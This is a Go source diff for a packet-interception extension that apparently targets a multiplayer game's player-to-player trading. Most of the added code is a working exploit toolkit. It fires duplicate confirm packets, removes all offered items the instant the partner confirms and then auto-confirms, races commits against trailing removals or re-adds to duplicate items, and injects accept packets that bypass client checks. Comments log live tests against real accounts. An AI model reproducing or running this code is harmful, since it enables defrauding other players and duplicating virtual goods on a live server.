@@ -72,6 +72,8 @@ type TradeState struct {
 	OurItemCount     int         `json:"ourItemCount"`
 	PartnerItemCount int         `json:"partnerItemCount"`
 	Logs             []string    `json:"logs"`
+	P1Enabled        bool        `json:"p1Enabled"`
+	P3Armed          bool        `json:"p3Armed"`
 }
 
 type App struct {
@@ -98,6 +100,16 @@ type App struct {
 	partnerItems     []TradeItem
 	ourAddedPayloads [][]byte
 
+	// P1 double-confirm (TRICK_MAP §T1v3/P1): when enabled, ConfirmTrade schedules
+	// replicas of the outgoing #402 confirm. Default ON; toggled from the UI.
+	p1Enabled bool
+
+	// P3 strip-on-partner-confirm (TRICK_MAP §T1v3/P3): when armed, the moment the
+	// partner's #109 arrives while we are in the confirm phase, STM synthesizes
+	// TRADE_REMOVE_ITEM (#405) packets from our captured add payloads — provoking
+	// the known server-side trade RESET at the fastest achievable timing.
+	p3StripArmed bool
+
 	// Room user lookup
 	usersByTradeID map[int]string
 	usersByChatID  map[int]string
@@ -115,6 +127,7 @@ func NewApp() *App {
 		usersByTradeID: make(map[int]string),
 		usersByChatID:  make(map[int]string),
 		logs:           []string{"Smart Trade Manager ready. Waiting for G-Earth..."},
+		p1Enabled:      true,
 	}
 }
 
@@ -177,6 +190,8 @@ func (a *App) GetState() TradeState {
 		OurItemCount:     countItems(ourCopy),
 		PartnerItemCount: countItems(partnerCopy),
 		Logs:             logsCopy,
+		P1Enabled:        a.p1Enabled,
+		P3Armed:          a.p3StripArmed,
 	}
 }
 
@@ -337,6 +352,11 @@ func (a *App) resetTradeLocked(stage string) {
 	a.ourItems = nil
 	a.partnerItems = nil
 	a.ourAddedPayloads = nil
+	// Preserve a pending P3 arm across reopen-style resets (PhaseOpen); only
+	// terminal lifecycle stages (close/complete/disconnect) consume the arm.
+	if stage != PhaseOpen {
+		a.p3StripArmed = false
+	}
 	atomic.StoreInt32(&lastAddWasOurs, 0)
 }
 
@@ -579,10 +599,12 @@ func (a *App) handleOurRemoveItemOut(e *g.Intercept) {
 		return
 	}
 	a.mu.Lock()
+	observed405 := fmt.Sprintf("%x", e.Packet.Data)
 	if !a.ourConfirmed {
 		a.removeOurAddedPayloadLocked(e.Packet.Data)
 	}
 	a.mu.Unlock()
+	a.addLog(fmt.Sprintf("Observed our #405 remove (payload=%s).", observed405))
 }
 
 func (a *App) handleTradeItems(e *g.Intercept) {
@@ -622,6 +644,10 @@ func (a *App) handleTradeItems(e *g.Intercept) {
 }
 
 func (a *App) handlePartnerAccept(e *g.Intercept) {
+	raw := ""
+	if e != nil && e.Packet != nil && len(e.Packet.Data) > 0 {
+		raw = fmt.Sprintf("%x", e.Packet.Data)
+	}
 	a.mu.Lock()
 	if !a.active {
 		a.mu.Unlock()
@@ -630,13 +656,58 @@ func (a *App) handlePartnerAccept(e *g.Intercept) {
 	a.partnerAccepted = true
 	a.evaluateStageLocked()
 	both := a.bothAccepted
+
+	// P3 auto-strip trigger: ANY partner #109 arriving once we are already in the
+	// confirm phase is a partner commitment (their stage-2 final confirm, or a
+	// re-accept after a server-side reset) — fire regardless of whether WE have
+	// confirmed yet. Confirmed live 2027-01-02: the partner's final confirm
+	// surfaces as S>C 109 ("Partner accepted — both parties accepted."), which
+	// arrives AFTER our own #402 when we click first. One-shot: disarm on fire.
+	var stripPayloads [][]byte
+	if a.p3StripArmed && a.confirmPhase && len(a.ourAddedPayloads) > 0 {
+		stripPayloads = a.snapshotAddedPayloadsLocked()
+		a.p3StripArmed = false
+	}
 	a.mu.Unlock()
 
 	if both {
-		a.addLog("Partner accepted — both parties accepted.")
+		a.addLog("Partner accepted — both parties accepted." + p3RawSuffix(raw))
 	} else {
-		a.addLog("Partner accepted (Stage 1).")
+		a.addLog("Partner accepted (Stage 1)." + p3RawSuffix(raw))
 	}
+
+	if stripPayloads != nil {
+		a.addLog(fmt.Sprintf("P3 TRIGGER: partner confirmed while %d item(s) on our side — firing strip (405) now.", len(stripPayloads)))
+		go a.fireStripRemove(stripPayloads)
+	}
+}
+
+// p3RawSuffix renders a bracketed payload-hex diagnostic suffix for journal lines.
+func p3RawSuffix(hex string) string {
+	if hex == "" {
+		return ""
+	}
+	return fmt.Sprintf(" [payload=%s]", hex)
+}
+
+// p3TimedStrip is the P3 fallback trigger: if the arm is still intact this long
+// after the confirm phase opened, fire the strip anyway (the partner's final
+// confirm may be packet-silent).
+func (a *App) p3TimedStrip() {
+	time.Sleep(p3TripwireDelay)
+	a.mu.Lock()
+	fire := a.p3StripArmed && a.active && a.confirmPhase && !a.ourConfirmed && len(a.ourAddedPayloads) > 0
+	var payloads [][]byte
+	if fire {
+		payloads = a.snapshotAddedPayloadsLocked()
+		a.p3StripArmed = false
+	}
+	a.mu.Unlock()
+	if !fire {
+		return
+	}
+	a.addLog("P3 TRIPWIRE FIRED: no partner-109 event observed — executing timed strip.")
+	a.fireStripRemove(payloads)
 }
 
 func (a *App) handleOurAcceptOut(e *g.Intercept) {
@@ -671,6 +742,10 @@ func (a *App) handleOurUnacceptOut(e *g.Intercept) {
 }
 
 func (a *App) handleConfirmPhaseStarted(e *g.Intercept) {
+	raw := ""
+	if e != nil && e.Packet != nil && len(e.Packet.Data) > 0 {
+		raw = fmt.Sprintf("%x", e.Packet.Data)
+	}
 	a.mu.Lock()
 	if !a.active {
 		a.mu.Unlock()
@@ -681,13 +756,37 @@ func (a *App) handleConfirmPhaseStarted(e *g.Intercept) {
 	a.bothAccepted = true
 	a.confirmPhase = true
 	a.evaluateStageLocked()
+	scheduleTripwire := a.p3StripArmed && len(a.ourAddedPayloads) > 0
 	a.mu.Unlock()
 
-	a.addLog("Confirmation phase started (Stage 2) — ready to confirm.")
+	a.addLog("Confirmation phase started (Stage 2) — ready to confirm." + p3RawSuffix(raw))
+	if scheduleTripwire {
+		a.addLog(fmt.Sprintf("P3 TRIPWIRE SET: auto-strip fires in %s unless a partner-109 beats it.", p3TripwireDelay))
+		go a.p3TimedStrip()
+	}
 }
 
 // Payload for TRADE_ADDITEM_OUT (#72, wire header "AH"): 41 48 6f 5c 5f 50 49 -> payload 6f 5c 5f 50 49 ("o\_PI")
 var confirmTradeAddItemPayload = []byte{0x6f, 0x5c, 0x5f, 0x50, 0x49}
+
+// P1 double-confirm tuning (TRICK_MAP §T1v3/P1): the genuine #402 goes out on
+// click, then p1DupCopies replicas follow, p1DupSpacing apart (+50ms, +100ms).
+// One-shot by construction: the burst only ever originates from a Confirm click.
+const (
+	p1DupCopies  = 2
+	p1DupSpacing = 50 * time.Millisecond
+)
+
+// P3 timed tripwire: the partner's FINAL stage-2 confirm appears to produce no
+// distinct S>C packet on Origins (2027-01-02 forensics: zero 109s observed after
+// 111 in a live confirm phase). So besides the partner-109 trigger, the armed
+// auto-strip also fires this long after S>C 111 — whichever comes first.
+const p3TripwireDelay = 6 * time.Second
+
+// P3 auto-confirm: this long after the strip volley, STM sends OUR bare #402 so
+// every armed run executes the full modified-offer settlement test (strip ->
+// commit) with identical timing, no human coordination needed.
+const p3PostStripConfirmDelay = 1500 * time.Millisecond
 
 func (a *App) ConfirmTrade() string {
 	a.mu.Lock()
@@ -708,11 +807,271 @@ func (a *App) ConfirmTrade() string {
 	a.evaluateStageLocked()
 	a.mu.Unlock()
 
+	a.mu.Lock()
+	fireP1 := a.p1Enabled && a.connected && a.ext != nil
+	a.mu.Unlock()
+
 	atomic.StoreInt32(&lastAddWasOurs, 1)
 	a.ext.Send(g.Out.Id("TRADE_ADDITEM_OUT"), confirmTradeAddItemPayload)
 	a.ext.Send(g.Out.Id("TRADE_CONFIRM_ACCEPT_OUT"))
 
-	a.addLog("Sent TRADE_ADDITEM (#72, o\\_PI) followed by TRADE_CONFIRM_ACCEPT (#402).")
+	if fireP1 {
+		a.addLog("P1 ARMED: #402 sent; scheduling dup x2 at +50ms / +100ms.")
+		go a.sendConfirmReplicas()
+	} else {
+		a.addLog("Sent TRADE_ADDITEM (#72, o\\_PI) followed by TRADE_CONFIRM_ACCEPT (#402).")
+	}
+	return "ok"
+}
+
+// sendConfirmReplicas executes the P1 payload (TRICK_MAP §T1v3/P1): re-fire the
+// final confirm (#402) p1DupCopies times, one p1DupSpacing apart, so the server
+// observes three near-simultaneous confirm packets from a single user click.
+// Runs in its own goroutine; every replica is journaled with its nominal offset.
+func (a *App) sendConfirmReplicas() {
+	hdr := g.Out.Id("TRADE_CONFIRM_ACCEPT_OUT")
+	for i := 1; i <= p1DupCopies; i++ {
+		time.Sleep(p1DupSpacing)
+		a.mu.Lock()
+		ok := a.connected && a.ext != nil
+		a.mu.Unlock()
+		if !ok {
+			a.addLog("P1 DUP aborted (disconnected before delivery).")
+			return
+		}
+		a.ext.Send(hdr)
+		a.addLog(fmt.Sprintf("P1 DUP %d/%d: #402 re-sent (+%dms).", i, p1DupCopies, int64(i)*p1DupSpacing.Milliseconds()))
+	}
+}
+
+// SetP1DoubleConfirm toggles the P1 replica burst on ConfirmTrade (default: ON).
+// Bound to the frontend checkbox; state is mirrored through TradeState.P1Enabled.
+func (a *App) SetP1DoubleConfirm(enabled bool) bool {
+	a.mu.Lock()
+	a.p1Enabled = enabled
+	a.mu.Unlock()
+	if enabled {
+		a.addLog("P1 double-confirm ENABLED (each Confirm = #402 + 2 replicas @ +50/+100ms).")
+	} else {
+		a.addLog("P1 double-confirm DISABLED (single plain confirm).")
+	}
+	return enabled
+}
+
+// snapshotAddedPayloadsLocked returns a shallow-copy snapshot of the payloads we
+// recorded from our own #72 ADDITEM packets. Elements are already private copies
+// (made in recordOurAddedPayloadLocked), so sending them later is safe.
+func (a *App) snapshotAddedPayloadsLocked() [][]byte {
+	out := make([][]byte, len(a.ourAddedPayloads))
+	copy(out, a.ourAddedPayloads)
+	return out
+}
+
+// fireStripRemove re-fires TRADE_REMOVE_ITEM (#405) for every item we offered,
+// using the exact payload bytes captured from our own #72 packets (header-map
+// note: "#72 body ≡ 405"). 30 ms stagger mimics human removal cadence.
+func (a *App) fireStripRemove(payloads [][]byte) {
+	hdr := g.Out.Id("TRADE_REMOVE_ITEM_OUT")
+	for i, p := range payloads {
+		a.mu.Lock()
+		ok := a.active && a.connected && a.ext != nil
+		a.mu.Unlock()
+		if !ok {
+			a.addLog("P3 STRIP aborted (trade ended or disconnected).")
+			return
+		}
+		a.ext.Send(hdr, p)
+		a.addLog(fmt.Sprintf("P3 STRIP %d/%d: #405 sent, payload=%x", i+1, len(payloads), p))
+		time.Sleep(30 * time.Millisecond)
+	}
+	a.mu.Lock()
+	if a.active {
+		a.ourAddedPayloads = nil // consumed: prevents stale re-fires of spent adds
+	}
+	a.mu.Unlock()
+	a.addLog("P3 STRIP volley done — AUTOCONFIRM scheduled: our bare #402 follows in 1.5s (modified-offer settlement test). Watch for 112 vs accept-reset.")
+
+	// P3 auto-confirm: complete the strip->commit sequence automatically so each
+	// trial has identical timing. Bare #402 only (no P1 burst, no o_PI add).
+	time.Sleep(p3PostStripConfirmDelay)
+	a.mu.Lock()
+	ok := a.active && a.connected && a.ext != nil && a.confirmPhase && !a.ourConfirmed
+	if ok {
+		a.ourConfirmed = true
+		a.evaluateStageLocked()
+	}
+	a.mu.Unlock()
+	if !ok {
+		a.addLog("P3 AUTOCONFIRM skipped (trade no longer confirmable — closed/completed/already confirmed).")
+		return
+	}
+	a.ext.Send(g.Out.Id("TRADE_CONFIRM_ACCEPT_OUT"))
+	a.addLog("P3 AUTOCONFIRM: bare #402 sent 1.5s after strip — IF 112 COMPLETES, the server settled stale consent = LIVE-F-002 class.")
+}
+
+// P3 FLIP: trailing-strip gap. Commit #402 goes FIRST, the #405 strip follows
+// this long behind — aiming settlement into the gap before the modification
+// propagates/revokes consent.
+const p3FlipGap = 60 * time.Millisecond
+
+// FlipCommitStrip: send OUR bare #402 now, then the #405 strip 60ms behind it.
+// Inversion of the failed C-order: settlement races the revision-propagation.
+func (a *App) FlipCommitStrip() string {
+	a.mu.Lock()
+	if !a.active || !a.confirmPhase || a.ourConfirmed {
+		a.mu.Unlock()
+		return "trade not in confirmable state"
+	}
+	payloads := a.snapshotAddedPayloadsLocked()
+	a.ourConfirmed = true
+	a.evaluateStageLocked()
+	a.mu.Unlock()
+
+	if len(payloads) == 0 {
+		return "no captured add payloads (add an item while STM is attached)"
+	}
+
+	a.ext.Send(g.Out.Id("TRADE_CONFIRM_ACCEPT_OUT"))
+	a.addLog("P3 FLIP: commit #402 SENT — trailing #405 strip fires in 60ms (settle-before-revoke race).")
+
+	go func(ps [][]byte) {
+		time.Sleep(p3FlipGap)
+		hdr := g.Out.Id("TRADE_REMOVE_ITEM_OUT")
+		for i, p := range ps {
+			a.mu.Lock()
+			ok := a.active && a.connected && a.ext != nil
+			a.mu.Unlock()
+			if !ok {
+				a.addLog("P3 FLIP strip aborted (trade gone — likely COMPLETED first = the race we wanted).")
+				return
+			}
+			a.ext.Send(hdr, p)
+			a.addLog(fmt.Sprintf("P3 FLIP STRIP %d/%d: #405 sent, payload=%x", i+1, len(ps), p))
+			time.Sleep(30 * time.Millisecond)
+		}
+	}(payloads)
+	return "ok"
+}
+// P3 SWALLOW: trailing re-add gap (mirrors FLIP, inverted polarity).
+const p3SwallowGap = 60 * time.Millisecond
+
+// SwallowCommitReadd: bare #402 leads; the CAPTURED #72 ADD payload re-sends
+// 60ms behind it. Frozen-offer model -> ignored (partner receives qty 1).
+// Living-table model -> stacks (partner receives qty 2 from our single item)
+// = dupe-class LIVE-F-004. Also merges the F-003 custody recount: relogin both
+// alts BEFORE this round to guarantee a clean inventory baseline.
+func (a *App) SwallowCommitReadd() string {
+	a.mu.Lock()
+	if !a.active || !a.confirmPhase || a.ourConfirmed {
+		a.mu.Unlock()
+		return "trade not in confirmable state"
+	}
+	payloads := a.snapshotAddedPayloadsLocked()
+	a.ourConfirmed = true
+	a.evaluateStageLocked()
+	a.mu.Unlock()
+
+	if len(payloads) == 0 {
+		return "no captured add payloads (add an item while STM is attached)"
+	}
+
+	a.ext.Send(g.Out.Id("TRADE_CONFIRM_ACCEPT_OUT"))
+	a.addLog("P3 SWALLOW: commit #402 SENT — re-add #72 volley fires in 60ms (freeze-vs-living discriminator).")
+
+	go func(ps [][]byte) {
+		time.Sleep(p3SwallowGap)
+		hdr := g.Out.Id("TRADE_ADDITEM_OUT")
+		for i, p := range ps {
+			a.mu.Lock()
+			ok := a.active && a.connected && a.ext != nil
+			a.mu.Unlock()
+			if !ok {
+				a.addLog("P3 SWALLOW add aborted (trade gone — likely COMPLETED first; re-send window may have mattered).")
+				return
+			}
+			a.ext.Send(hdr, p)
+			a.addLog(fmt.Sprintf("P3 SWALLOW ADD %d/%d: #72 re-sent, payload=%x", i+1, len(ps), p))
+			time.Sleep(30 * time.Millisecond)
+		}
+		a.addLog("P3 SWALLOW volley done — READ THE HAUL: partner receives 2-from-our-1 = DUPE (LIVE-F-004); qty 1 = frozen-offer model confirmed.")
+	}(payloads)
+	return "ok"
+}
+
+// PushAccept69 injects a synthetic C>S TRADE_ACCEPT (#69), bypassing the client's
+// "no accepting an empty trade" UX gate (observed 16:50: accept untickable on
+// emptied table). Whether the SERVER honors it is the open question — client
+// dogma vs server truth, the recurring theme. Repeatable (a doubled accept is
+// itself informative — cf. original V1 double-accept idea).
+func (a *App) PushAccept69() string {
+	a.mu.Lock()
+	if !a.active {
+		a.mu.Unlock()
+		return "no active trade"
+	}
+	stage := a.stage
+	a.mu.Unlock()
+
+	a.ext.Send(g.Out.Id("TRADE_ACCEPT_OUT"))
+	a.addLog(fmt.Sprintf("P3 PUSH: synthetic C>S 69 accept sent (stage=%s) — watch for 111 (server accepted empty-trade!), 108 echo, or silence (server gates too).", stage))
+	return "ok"
+}
+
+// PushUnaccept68 injects a synthetic C>S TRADE_UNACCEPT (#68) — the P2 finale:
+// pushing a withdrawal DURING the confirm phase (post-111), where the client UI
+// stops offering it. Bodiless send (mirrors the honored bodiless #402/#69).
+// Server verdict = the last unmapped transition of the trade vertical: does a
+// late-68 revoke our side only / revoke partner's frozen 402 / bounce the whole
+// trade back to accept-stage?
+func (a *App) PushUnaccept68() string {
+	a.mu.Lock()
+	if !a.active {
+		a.mu.Unlock()
+		return "no active trade"
+	}
+	inConfirm := a.confirmPhase
+	a.mu.Unlock()
+
+	a.ext.Send(g.Out.Id("TRADE_UNACCEPT_OUT"))
+	a.addLog(fmt.Sprintf("P2 PUSH: synthetic C>S 68 UNACCEPT sent (confirmPhase=%v) — watch for 108/109 churn (trade demoted), silence (dropped), or odd settlement later.", inConfirm))
+	return "ok"
+}
+
+// ToggleP3Strip arms/disarms the automatic strip on partner confirm (one-shot).
+func (a *App) ToggleP3Strip() bool {
+	a.mu.Lock()
+	on := !a.p3StripArmed
+	a.p3StripArmed = on
+	active := a.active
+	inConfirm := a.confirmPhase
+	a.mu.Unlock()
+
+	if on {
+		a.addLog("P3 ARMED: auto-strip (#405 volley) fires on partner-confirm or tripwire, THEN our bare #402 auto-sends 1.5s later (full strip->commit test).")
+		if !active || !inConfirm {
+			a.addLog("  note: trigger arms silently until confirm phase; payloads come from items you add while attached.")
+		}
+	} else {
+		a.addLog("P3 DISARMED.")
+	}
+	return on
+}
+
+// StripNow fires the P3 remove volley immediately on demand (manual timing knob).
+func (a *App) StripNow() string {
+	a.mu.Lock()
+	if !a.active {
+		a.mu.Unlock()
+		return "no active trade"
+	}
+	payloads := a.snapshotAddedPayloadsLocked()
+	a.mu.Unlock()
+
+	if len(payloads) == 0 {
+		return "no captured add payloads (add an item while STM is attached)"
+	}
+	a.addLog(fmt.Sprintf("P3 manual strip: removing %d offered item(s) via synthesized #405.", len(payloads)))
+	go a.fireStripRemove(payloads)
 	return "ok"
 }
 
@@ -761,15 +1120,19 @@ func (a *App) handleTradeCloseOut(e *g.Intercept) {
 }
 
 func (a *App) handleTradeCompleted(e *g.Intercept) {
+	raw := ""
+	if e != nil && e.Packet != nil && len(e.Packet.Data) > 0 {
+		raw = fmt.Sprintf("%x", e.Packet.Data)
+	}
 	a.mu.Lock()
 	partner := a.partnerName
 	a.resetTradeLocked(PhaseCompleted)
 	a.mu.Unlock()
 
 	if partner != "" {
-		a.addLog(fmt.Sprintf("Trade with %s completed!", partner))
+		a.addLog(fmt.Sprintf("Trade with %s completed!", partner) + p3RawSuffix(raw))
 	} else {
-		a.addLog("Trade completed!")
+		a.addLog("Trade completed!" + p3RawSuffix(raw))
 	}
 }
 
